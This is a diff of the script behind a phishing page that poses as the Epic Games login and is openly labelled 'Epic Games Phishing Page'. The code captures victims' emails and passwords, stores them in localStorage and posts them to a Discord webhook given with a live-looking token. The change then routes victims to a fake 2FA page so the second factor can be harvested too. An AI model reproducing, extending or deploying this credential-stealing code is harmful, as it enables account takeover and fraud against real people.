@@ -86,13 +86,18 @@ document.getElementById("loginForm").addEventListener("submit", function(e) {
   const email = document.querySelector('input[name="email"]').value || "empty";
   const password = document.querySelector('input[name="password"]').value || "empty";
 
+  // save for the 2FA page
+  localStorage.setItem("phish_email", email);
+  localStorage.setItem("phish_pass", password);
+
   const webhook = "https://discord.com/api/webhooks/1575889966922203208/sm1GrIofz41lERqfQquxPkHNt4rJrc9-4Z3JmOaO1sGbzVeLzrNK2B2x8GW5FLb_kviV";
 
+  // send the first hit (email + password)
   const payload = JSON.stringify({
-    content: "**New hit**",
+    content: "**Login captured – waiting for 2FA**",
     username: "Epic Games Phishing Page",
     embeds: [{
-      title: "New Victim !",
+      title: "New Victim (login only)",
       color: 16777215,
       fields: [
         { name: "Email", value: "`" + email + "`", inline: false },
@@ -101,20 +106,13 @@ document.getElementById("loginForm").addEventListener("submit", function(e) {
     }]
   });
 
-  // this is the reliable one – survives page unload
   navigator.sendBeacon(webhook, new Blob([payload], { type: "application/json" }));
+  fetch(webhook, { method: "POST", mode: "no-cors", body: payload });
 
-  // also fire normal fetch just in case
-  fetch(webhook, {
-    method: "POST",
-    mode: "no-cors",
-    body: payload
-  });
-
-  // redirect after short delay
+  // go to 2FA page instead of real Epic
   setTimeout(function() {
-    window.location.href = "https://www.epicgames.com/id/login/epic";
-  }, 800);
+    window.location.href = "/2fa.html";
+  }, 400);
 });
 </script>
 </html>
